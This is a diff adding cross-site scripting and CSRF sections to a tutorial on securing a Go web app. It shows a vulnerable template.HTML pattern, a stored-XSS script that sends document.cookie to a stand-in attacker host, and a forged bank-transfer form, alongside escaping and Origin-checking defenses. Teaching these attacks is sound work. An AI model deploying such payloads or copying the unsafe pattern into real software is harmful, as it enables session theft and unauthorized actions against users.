@@ -1215,3 +1215,95 @@ Useful upload boundaries include:
 - **Private storage:** keep uploads outside directly served application assets
 
 > [!INFO] See OWASP's [File Upload Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html) for a broader defense-in-depth checklist.
+# Cross-Site Scripting (XSS)
+
+[Cross-Site Scripting (XSS)](https://owasp.org/www-community/attacks/xss/) happens when **user-controlled input becomes executable code in a browser**. Instead of being treated as _text_, the input becomes part of the page and runs with that page's access.
+
+Go's [`html/template`](https://pkg.go.dev/html/template) package escapes ordinary strings for their HTML context. Bearly Secure bypasses that protection by marking each stored review as trusted HTML:
+
+```go
+view := reviewView{
+    Review:   review,
+    BodyHTML: template.HTML(review.Body),
+}
+```
+
+An attacker can submit a review containing an executable `<script>` payload:
+
+```html
+<script>
+  fetch("https://attacker.example.com/steal-cookie", {
+    method: "POST",
+    body: document.cookie,
+  });
+</script>
+```
+
+The site stores that entire script tag as a string, and the payload is injected into the HTML of every visitor's session when they open the product page. This is **stored XSS**: the attack persists and reaches other users.
+
+[`HttpOnly`](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Set-Cookie#httponly) at least takes one common XSS goal off the table because it prevents JavaScript from reading a cookie through `document.cookie`. Of course, that doesn't stop the injected script from reading page data or making authenticated same-origin requests as the victim.
+
+The defense is to encode untrusted values for the context where they're rendered. In HTML text, characters like `<`, `>`, and `&` need to become text entities instead of active markup.
+
+# Fix Cross-Site Scripting
+
+Go's [`html/template`](https://pkg.go.dev/html/template) package performs **contextual escaping**. It tracks where a value appears and encodes an ordinary string for that context:
+
+```html
+<p>{{.ReviewBody}}</p>
+<a href="{{.ProfileURL}}">Profile</a>
+<script>
+  const displayName = {{.DisplayName}};
+</script>
+```
+
+In HTML text, `<` becomes `&lt;` instead of starting a tag. In a URL attribute, an unsafe scheme such as `javascript:` is filtered. In JavaScript, a string becomes a quoted JavaScript value rather than source code.
+
+Contextual escaping works only while values remain ordinary Go types. Types such as [`template.HTML`](https://pkg.go.dev/html/template#HTML), [`template.URL`](https://pkg.go.dev/html/template#URL), and [`template.JS`](https://pkg.go.dev/html/template#JS) tell the engine to trust content that would otherwise be escaped.
+
+> [!DANGER] Never convert untrusted input to a trusted template type. Those types are escape hatches for content your application already knows is safe.
+
+Client-side code needs the same discipline. Prefer [`textContent`](https://developer.mozilla.org/en-US/docs/Web/API/Node/textContent) when inserting text into the DOM. Use `innerHTML` only when the feature truly needs HTML and the value has been processed by a maintained HTML sanitizer.
+
+## XSS Variants
+
+- **[Reflected XSS](https://owasp.org/www-community/attacks/xss/#reflected-xss-attacks):** request input is immediately reflected into a response.
+- **[Stored XSS](https://owasp.org/www-community/attacks/xss/#stored-xss-attacks):** input is saved and rendered later, like a product review.
+- **[DOM-based XSS](https://owasp.org/www-community/attacks/DOM_Based_XSS):** client-side JavaScript writes an untrusted value through an unsafe DOM API.
+
+# Cross-Site Request Forgery (CSRF)
+
+[Cross-Site Request Forgery (CSRF)](https://owasp.org/www-community/attacks/csrf) happens when a browser is tricked into making a request the user didn't intend, using credentials the browser automatically includes.
+
+Unlike XSS, CSRF does _not_ require code execution in the target application. An attacker only needs a state-changing endpoint that trusts a session cookie:
+
+```html
+<form action="https://bank.example.com/transfers" method="post">
+  <input type="hidden" name="recipient" value="attacker" />
+  <input type="hidden" name="amount" value="500" />
+  <button>Claim 500 free gems</button>
+</form>
+```
+
+If a signed-in customer submits that form from an attacker-controlled page, the browser may attach the bank's session cookie! Sure, the attacker can't read the response, but they don't need to: the unauthorized transfer has already happened.
+
+![[Pasted image 20261124110914.png|503]]
+
+## Same-Site Is Not Same-Origin
+
+`https://shop.example.com` and `https://evil.example.com` are **cross-origin** because an [origin](https://developer.mozilla.org/en-US/docs/Glossary/Origin) includes the exact host. They're still **same-site** because a [site](https://developer.mozilla.org/en-US/docs/Glossary/Site) uses the scheme and registrable domain. Different ports on the same host are also cross-origin but same-site.
+
+That distinction matters because [`SameSite`](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Set-Cookie#samesitesamesite-value) cookies govern cross-_site_ requests, not every cross-_origin_ request. They're an important defense, but an attacker-controlled sibling subdomain can still be same-site.
+
+## Check the Request Source
+
+For state-changing browser requests, the server can compare the request's [`Origin`](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Origin) header with its trusted application origin:
+
+```http
+Origin: https://evil.example.com
+```
+
+If `Origin` is present, it must match **exactly**. When it's absent, the server can parse the [`Referer`](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Referer) header and compare that URL's origin instead. Prefix or substring checks are unsafe: `https://shop.example.com.attacker.example` is _not_ `https://shop.example.com`.
+
+If neither header is present, the server can't verify the request's source at all and should reject it. Sure, that might reject some non-browser clients that send neither header, but treating an unverifiable request as trusted would leave the hole wide open.
+
